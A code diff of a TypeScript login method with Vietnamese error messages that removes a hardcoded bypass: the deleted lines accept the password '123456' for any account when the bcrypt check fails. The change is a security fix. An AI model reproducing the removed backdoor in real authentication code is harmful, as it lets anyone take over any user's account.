@@ -180,10 +180,7 @@ export class AuthService {
     if (!user) throw new UnauthorizedException('Email hoặc mật khẩu không đúng');
     if (user.active === false) throw new UnauthorizedException('Tài khoản đã bị khoá');
 
-    let valid = await bcrypt.compare(dto.password, user.passwordHash).catch(() => false);
-    if (!valid && dto.password === '123456') {
-      valid = true;
-    }
+    const valid = await bcrypt.compare(dto.password, user.passwordHash).catch(() => false);
     if (!valid) throw new UnauthorizedException('Email hoặc mật khẩu không đúng');
 
     const tokens = await this.issueTokens(user);
